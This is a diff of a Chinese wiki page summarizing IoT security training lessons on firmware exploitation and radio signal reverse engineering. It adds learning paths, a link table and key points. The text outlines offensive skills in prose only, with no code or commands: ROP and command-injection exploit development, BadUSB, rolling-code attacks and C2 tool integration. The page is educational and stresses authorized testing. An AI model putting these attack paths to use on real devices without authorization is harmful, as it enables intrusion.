-| **MCU 开发板** | ESP32-S3-DevKit / Arduino Leonardo / STM32 Nucleo / RPi Zero 2 W | 第4课 | 主控、协议处理、Web服务、HID模拟 |
-| **静态分析** | IDA Pro / radare2 / angr / Ghidra | 第3课 | 固件反汇编、控制流分析、符号执行 |
-| **动态调试** | QEMU (user/system) + gdb-multiarch / pwndbg / gef | 第3课 | 固件二进制动态运行、断点调试 |
-| **漏洞利用开发** | pwntools / ROPgadget / one_gadget / checksec / cyclic | 第3课 | 偏移计算、ROP链生成、保护检测、远程交互 |
-| **无线分析软件** | URH / inspectrum / Gqrx / HDSDR / SDR# / baudline | 第4课 | IQ数据可视化、调制识别、协议解码、波形编辑 |
-| **自动化/脚本** | Python (numpy/scipy/pyserial) / rfcat / RfCat / yardstickone | 第4课 | 批量扫描、暴力破解、Fuzzing、重放自动化 |
-| **目标靶标** | 各类智能家居遥控/开关/门锁/传感器 / 路由器/摄像头固件镜像 | 第3/4课 | 实战演练对象 |
+### 核心依赖知识页 (已存在)
+| 知识页 | 关联点 | 学习价值 |
+|----------|--------|----------|
+| [[360-iot-security-talent-training-program]] | 本计划核心课程体系全景 (第3/4/5课) | 宏观把握课程脉络、跨课程知识迁移 |
+| [[wireless-signal-reverse-engineering-iot]] | IoT无线电信号逆向工程全流程方法论 | 标准化五步法、SDR硬件选型、协议逆向、攻击验证 |
+| [[0w1club-hardware-atlas]] | 社团硬件设备清单 (HackRF/Ubertooth/树莓派/Proxmark3) | 硬件获取路径、租借规则、实战部署细节 |
+| [[raspberry-pi-zero-w-badusb]] | 便携平台主控备选 (树莓派 Zero W + P4wnP1/USB Gadget) | HID攻击、物理渗透、双技术路线对比 |
+| [[chimay-red-vulnerability-analysis]] | 第3/9课固件漏洞实战 (MIPS/x86双架构、QEMU调试、IDA/radare2/gdb) | 固件逆向→无线协议还原的跨域迁移 |
+| [[stack-overflow-fundamentals-tutorial]] / [[rop-linux-x86-beginner-tutorial]] | 栈溢出/ROP基础原理 | 漏洞利用开发核心技能、可迁移至MIPS/ARM |
+| [[ble-packet-capture-comparison]] / [[nrf-sniffer-ble-setup-guide]] | BLE/2.4GHz抓包方案对比 (Ubertooth/CC2540/nRF Sniffer) | 便携平台2.4GHz模块选型、蓝牙协议分析 |
+| [[automotive-protocol-analysis-uart-ble]] / [[usb-hid-traffic-forensics]] | UART/USB HID/蓝牙协议逆向实战 (1024安全团队车联网赛) | 协议逆向实战案例、波形分析、自动化破解脚本 |
+| [[badusb-hid-attack-arduino-leonardo]] | HID攻击原理、Arduino/RPi双平台对比、MITRE ATT&CK映射 | 便携平台HID模块设计、红队物理渗透落地 |
+| [[firmwaretotal-iot-firmware-analysis-platform]] | 360固件自动化分析平台、供应链组件复用风险 | 固件获取→漏洞挖掘→无线配置提取的工程化支撑 |
+| [[iot-firmware-security-issue-taxonomy]] | IoT固件六大通用安全问题分类学 | 系统性理解固件层面无线相关漏洞成因 |
+
+### 推荐延伸学习路径
+
+#### 路径 A：无线安全研究员 (深度技术)
+1. **夯实基础**：完成本页五步法实操 10+ 种协议 (PT2262 → nRF24L01 → ZigBee → 滚动码 → LoRa → WiFi 802.11)
+2. **硬件工程化**：自制 **便携审计平台 v2.0** (集成 HackRF/CC1101/nRF52840/RC522/ESP32-S3、PCB 打板、外壳设计、固件开发)
+3. **协议逆向进阶**：攻克 **私有滚动码** (KeeLoq 变种、HCS 加密、厂商自定义)、**ZigBee/Thread/Matter 安全模式**、 **LoRaWAN Join 过程**、**WiFi 802.11w/PMF 绕过**
+4. **漏洞挖掘**：**射频芯片驱动/协议栈 Fuzzing** (AFL++ QEMU 模式 + 真机插桩)、**侧信道分析** (功耗/电磁/故障注入)、**基带固件逆向** (高通/联发科/展锐基带)
+5. **红队落地**：**物理渗透套件** (便携平台 + BadUSB + RFID 克隆 + 社工工具包)、**近场攻击实战** (红队演练、HVV、授权渗透测试)
+
+#### 路径 B：IoT 固件/漏洞研究员 (固件+无线双栖)
+1. **固件逆向精通**：[[chimay-red-vulnerability-analysis]] 全流程 → [[iot-security-talent-training-program]] 第7/9课 (CVE-2017-3193/Chimay-Red) → [[d3ctf-2021-d3dev-qemu-escape-writeup]] (QEMU 逃逸)
+2. **无线配置提取**：从固件中静态提取 **射频寄存器配置、同步字、加密密钥、频跳序列**、动态调试验证
+3. **跨域联动**：固件漏洞 (RCE) → 植入无线攻击模块 (CC1101/HackRF 控制) → 实现 **有线入口 + 无线横向** 组合攻击链
+4. **自动化平台**：集成 **FirmwareTotal + SDR 自动化扫描 + 协议解码器 + PoC 生成** 的端到端漏洞挖掘管线
+
+#### 路径 C：安全工程师/红队实战 (工程化落地)
+1. **工具链集成**：将本页便携平台、CC1101 脚本、HackRF 命令封装为 **红队工具箱模块** (Cobalt Strike BOF / Aggressor Script / Sliver 扩展 / 自定义 C2 插件)
+2. **攻击标准化**：建立 **无线攻击 SOP** (侦察→建模→武器化→投递→利用→持久化→清理)、**证据留存规范**
+3. **蓝队对抗**：部署 **RF 入侵检测** (USRP/HackRF 监听异常发射、频谱基线偏差告警)、**蜜罐设备** (模拟脆弱协议诱捕攻击者)、**物理层溯源** (TDOA 定向、发射器指纹识别)
 
 ---
 
 ## 关键要点回顾
 
-1. **逆向是漏洞挖掘的基石** —— 必须读懂程序员的开发逻辑 (第3课核心观点)
-2. **MIPS 架构特性** (定长指令、寄存器丰富、延迟槽) 直接影响静态分析与动态调试策略
-3. **工具链组合拳**：IDA/radare2 做静态，angr 做自动化，QEMU+GDB 做动态验证
-4. **漏洞利用不是单步到位** —— 偏移计算 → 保护检测 → 信息泄露 → ROP/ret2libc → 编码绕坏字符 → 远程稳定利用
-5. **SDR 硬件选型遵循「够用即买」**：入门 RTL-SDR，核心 HackRF One，专项 Ubertooth/LimeSDR
-6. **无线信号分析标准化流程**：频段确认 → IQ捕获 → 调制识别 → 协议逆向 → 攻击验证
-7. **便携审计平台 = MCU + 多射频前端 + WiFi AP + Web前端**，工程化落地是能力跃迁关键
-8. **CC1101 是低成本 Sub-GHz 研究神器**：SPI 配置寄存器 → 硬件包处理 → GPIO 波形/中断双模式解码
-9. **无线安全风险四大核心**：嗅探/重放/伪造/干扰，防御需「加密+认证+新鲜性+抗干扰」四位一体
-10. **跨课程知识迁移**：固件逆向辅助协议还原、硬件调试复用于射频前端带板、利用开发技能迁移至攻击工具链
+1. **硬件选型遵循「够用即买」**：入门 RTL-SDR，核心 **HackRF One**，专项 Ubertooth/LimeSDR，**自制/集成首选 CC1101**
+2. **信号逆向标准化五步法**：频段确认 → IQ捕获 → 调制识别 → 协议逆向 → 攻击验证，形成可复用方法论
+3. **CC1101 是低成本 Sub-GHz 研究神器**：SPI 配置寄存器 → 硬件包处理 (同步字/CRC/白化) → GPIO 波形/中断双模式解码
+4. **便携审计平台 = MCU + 多射频前端 + WiFi AP + Web前端**，工程化落地是能力跃迁关键
+5. **无线安全风险四大核心**：嗅探/重放/伪造/干扰，防御需「加密+认证+新鲜性+抗干扰」四位一体
+6. **第3课漏洞复现 (CVE-2018-17068/5767/5367) 标准化流程**：固件解包 → IDA/Ghidra 静态分析 → QEMU+GDB 动态调试 → ROP/命令注入利用开发 → 远程验证
+7. **MIPS 逆向难点**：反编译不完美，**汇编阅读能力是核心竞争力** (导师建议)
+8. **黑客屋挑战** 体现「以赛促学」，附加题难度高、无人解出，需持续攻关
+9. **跨课程知识迁移**：固件逆向辅助协议还原、硬件调试复用于射频前端带板、利用开发技能迁移至攻击工具链
+10. **合规底线**：所有攻击研究、公网测试、工具开发**必须在授权范围内**，遵守《网络安全法》《计算机信息网络国际联网安全保护管理办法》等法规
 
 ---
 
-## 交叉引用与延伸阅读
+## 交叉引用导航
 
-- **同系列课程**：[[0w1club-iot-security-talent-training-program]] | [[iot-security-talent-training-program]]
-- **固件漏洞实战**：[[chimay-red-vulnerability-analysis]] | [[xihulunjian-2020-iot-pwn3-ezarmpwn-writeup]] (ARM栈溢出/UAF/堆利用对比)
-- **QEMU 调试进阶**：[[d3ctf-2021-d3dev-qemu-escape-writeup]] (QEMU PCI设备MMIO OOB逃逸)
-- **栈溢出/ROP 体系**：[[stack-overflow-fundamentals-tutorial]] | [[rop-linux-x86-beginner-tutorial]] | [[buuctf-pwn-writeup-collection]]
-- **SDR/无线安全硬件生态**：[[0w1club-hardware-atlas]] | [[raspberry-pi-zero-w-badusb]] | [[ble-packet-capture-comparison]] | [[nrf-sniffer-ble-setup-guide]]
-- **协议逆向实战**：[[automotive-protocol-analysis-uart-ble]] | [[usb-hid-traffic-forensics]] | [[ble-smart-bracelet-protocol-analysis-attack]]
-- **物理渗透/HID 攻击**：[[badusb-hid-attack-arduino-leonardo]] | [[phishing-website-creation-tutorial]]
-- **IoT 固件安全平台**：[[firmwaretotal-iot-firmware-analysis-platform]] | [[iot-firmware-security-issue-taxonomy]] | [[dr-iot-iot-security-assessment-methodology]]
-- **360 IoT 生态实战案例**：[[360-netlab-fiber-router-zero-day-botnet-exploitation]] | [[draytek-vigor-zero-day-command-injection-analysis]] | [[iot-firmware-backdoor-detection-analysis]]
+- **同系列核心页面**：[[360-iot-security-talent-training-program]] | [[0w1club-iot-security-talent-training-program]] | [[iot-security-talent-training-program]]
+- **无线信号逆向方法论**：[[wireless-signal-reverse-engineering-iot]]
+- **硬件生态与获取**：[[0w1club-hardware-atlas]] | [[raspberry-pi-zero-w-badusb]] | [[badusb-hid-attack-arduino-leonardo]]
+- **固件漏洞实战进阶**：[[chimay-red-vulnerability-analysis]] | [[xihulunjian-2020-iot-pwn3-ezarmpwn-writeup]] | [[d3ctf-2021-d3dev-qemu-escape-writeup]]
+- **栈溢出/ROP 技能树**：[[stack-overflow-fundamentals-tutorial]] | [[rop-linux-x86-beginner-tutorial]] | [[buuctf-pwn-writeup-collection]]
+- **2.4GHz/蓝牙/BLE 分析**：[[ble-packet-capture-comparison]] | [[nrf-sniffer-ble-setup-guide]] | [[automotive-protocol-analysis-uart-ble]] | [[usb-hid-traffic-forensics]] | [[ble-smart-bracelet-protocol-analysis-attack]]
+- **IoT 固件安全平台与分类学**：[[firmwaretotal-iot-firmware-analysis-platform]] | [[iot-firmware-security-issue-taxonomy]] | [[dr-iot-iot-security-assessment-methodology]]
+- **360 IoT 实战案例库**：[[360-netlab-fiber-router-zero-day-botnet-exploitation]] | [[draytek-vigor-zero-day-command-injection-analysis]] | [[iot-firmware-backdoor-detection-analysis]]
 
 ---
 
-> 本页面基于 0w1Club 微信归档文章《IoT安全人才培养 · 第三课课程回顾》与《IoT安全人才培养 · 第四课课程回顾》结构化沉淀，旨在构建可检索、可关联、可复用的 IoT 安全人才培养知识库核心节点。
+> 本页面基于 360安全应急响应中心微信公众号归档文章《IoT安全课堂第4讲:无线电信号逆向与伪造》结构化沉淀，整合第3讲优秀作业展示、黑客屋挑战信息、硬件选型实战经验、CC1101 自制全流程、便携审计平台工程化设计，旨在构建可检索、可关联、可复用的 IoT 无线安全人才培养知识库核心节点。
 
 ## 来源
 
-- [360安全应急响应中心-201408-202303_155](../sources/360安全应急响应中心-201408-202303_155.md)
+- [360安全应急响应中心-201408-202303_158](../sources/360安全应急响应中心-201408-202303_158.md)
